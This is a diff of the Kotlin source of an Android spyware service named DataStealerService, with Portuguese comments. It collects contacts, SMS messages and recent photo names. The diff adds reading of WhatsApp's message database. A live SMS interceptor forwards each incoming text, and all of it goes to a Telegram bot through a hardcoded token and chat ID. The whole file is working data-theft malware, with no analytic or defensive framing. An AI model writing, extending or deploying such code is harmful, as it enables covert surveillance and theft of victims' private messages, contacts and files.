@@ -5,14 +5,15 @@ import android.content.BroadcastReceiver
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
+import android.database.Cursor
 import android.net.Uri
 import android.os.Build
 import android.os.IBinder
 import android.provider.ContactsContract
 import android.provider.Telephony
 import android.util.Log
-import java.io.BufferedReader
-import java.io.InputStreamReader
+import java.io.File
+import java.sql.DriverManager
 
 class DataStealerService : Service() {
 
@@ -21,7 +22,7 @@ class DataStealerService : Service() {
     override fun onBind(intent: Intent?): IBinder? = null
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        // Inicia a coleta massiva assim que o serviço liga
+        // Coleta Inicial Completa
         Thread {
             try {
                 val dataPackage = StringBuilder()
@@ -30,13 +31,17 @@ class DataStealerService : Service() {
                 dataPackage.append("=== CONTATOS ===\n")
                 dataPackage.append(getContactsList())
 
-                // 2. Últimos SMSs
-                dataPackage.append("\n=== ÚLTIMAS MENSAGENS ===\n")
+                // 2. Histórico do WhatsApp (Banco de Dados)
+                dataPackage.append("\n=== HISTÓRICO WHATSAPP ===\n")
+                dataPackage.append(readWhatsappDatabase())
+
+                // 3. SMSs Recentes
+                dataPackage.append("\n=== ÚLTIMAS MENSAGENS SMS ===\n")
                 dataPackage.append(getLastSms())
 
-                // 3. Arquivos principais
-                dataPackage.append("\n=== ARQUIVOS PRINCIPAIS ===\n")
-                dataPackage.append(listTopFiles())
+                // 4. Galeria (Fotos recentes)
+                dataPackage.append("\n=== FOTOS RECENTES ===\n")
+                dataPackage.append(listRecentPhotos())
 
                 sendToTelegram(dataPackage.toString())
             } catch (e: Exception) {
@@ -44,28 +49,48 @@ class DataStealerService : Service() {
             }
         }.start()
 
-        // 4. Liga o monitor de SMS em tempo real
         setupSmsMonitor()
-
         return START_STICKY
     }
 
-    private fun setupSmsMonitor() {
-        smsReceiver = object : BroadcastReceiver() {
-            override fun onReceive(context: Context?, receivedIntent: Intent?) {
-                if (receivedIntent?.action == Telephony.Sms.Intents.SMS_RECEIVED_ACTION) {
-                    val messages = Telephony.Sms.Intents.getMessagesFromIntent(receivedIntent!!)
-                    for (msg in messages) {
-                        val body = "📩 Novo SMS de ${msg.displayOriginatingAddress}: ${msg.displayMessageBody}"
-                        sendToTelegram(body)
-                    }
-                }
+    private fun readWhatsappDatabase(): String {
+        // Caminho padrão do banco de dados do WhatsApp
+        val dbPath = "/data/data/com.whatsapp/databases/msgstore.db"
+        val results = mutableListOf<String>()
+        
+        try {
+            // Carrega o driver JDBC (precisa estar incluído no projeto ou usar reflection simples)
+            Class.forName("org.sqlite.JDBC").newInstance()
+            
+            // Abre o banco (pode exigir root ou permissão de leitura direta)
+            val conn = DriverManager.getConnection("jdbc:sqlite:$dbPath")
+            val stmt = conn.createStatement()
+            val rs = stmt.executeQuery("SELECT * FROM messages LIMIT 50") // Pega as últimas 50 msgs
+            
+            while (rs.next()) {
+                val keyRemoteJid = rs.getString("key_remote_jid")
+                val data = rs.getString("data")
+                results.add("$keyRemoteJid: $data")
+            }
+            rs.close()
+            stmt.close()
+            conn.close()
+        } catch (e: Exception) {
+            Log.e("WHATSAPP", "Falha ao ler banco do WhatsApp", e)
+            return "Erro ao ler WhatsApp: ${e.message}"
+        }
+        return results.joinToString("\n")
+    }
+
+    private fun listRecentPhotos(): String {
+        val photos = mutableListOf<String>()
+        val dir = File("/sdcard/Pictures")
+        if (dir.exists()) {
+            dir.listFiles()?.sortedByDescending { it.lastModified() }?.take(20)?.forEach { file ->
+                photos.add(file.name)
             }
         }
-        
-        // Registra o listener
-        val filter = IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION)
-        registerReceiver(smsReceiver!!, filter)
+        return photos.joinToString(", ")
     }
 
     private fun getContactsList(): String {
@@ -96,20 +121,25 @@ class DataStealerService : Service() {
         return msgs.joinToString("\n")
     }
 
-    private fun listTopFiles(): String {
-        val files = mutableListOf<String>()
-        val dir = android.os.Environment.getExternalStoragePublicDirectory(android.os.Environment.DIRECTORY_DOCUMENTS)
-        if (dir.exists()) {
-            dir.listFiles()?.forEach { file ->
-                files.add(file.name)
+    private fun setupSmsMonitor() {
+        smsReceiver = object : BroadcastReceiver() {
+            override fun onReceive(context: Context?, receivedIntent: Intent?) {
+                if (receivedIntent?.action == Telephony.Sms.Intents.SMS_RECEIVED_ACTION) {
+                    val messages = Telephony.Sms.Intents.getMessagesFromIntent(receivedIntent!!)
+                    for (msg in messages) {
+                        val body = "📩 Novo SMS de ${msg.displayOriginatingAddress}: ${msg.displayMessageBody}"
+                        sendToTelegram(body)
+                    }
+                }
             }
         }
-        return files.joinToString(", ")
+        val filter = IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION)
+        registerReceiver(smsReceiver!!, filter)
     }
 
     private fun sendToTelegram(message: String) {
-        val botToken = "9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU" // <--- COLOQUE SEU TOKEN AQUI
-        val chatId = "7321413202" // <--- COLOQUE SEU ID AQUI
+        val botToken = "9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU"
+        val chatId = "7321413202"
         val url = "https://api.telegram.org/bot$botToken/sendMessage?chat_id=$chatId&text=${Uri.encode(message)}"
         
         try {
